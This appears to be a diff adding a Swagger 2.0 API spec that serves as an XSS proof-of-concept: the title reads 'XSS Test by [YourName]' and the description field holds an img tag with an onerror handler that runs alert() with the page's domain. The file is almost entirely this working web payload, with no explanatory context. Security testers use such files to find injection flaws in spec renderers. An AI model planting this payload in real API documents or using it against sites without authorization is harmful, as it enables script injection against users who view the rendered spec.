@@ -1,0 +1,9 @@
+{
+  "swagger": "2.0",
+  "info": {
+    "title": "XSS Test by [YourName]",
+    "description": "<img src=x onerror=alert('XSS_Confirmed_on_'+document.domain)>",
+    "version": "1.0.0"
+  },
+  "paths": {}
+}
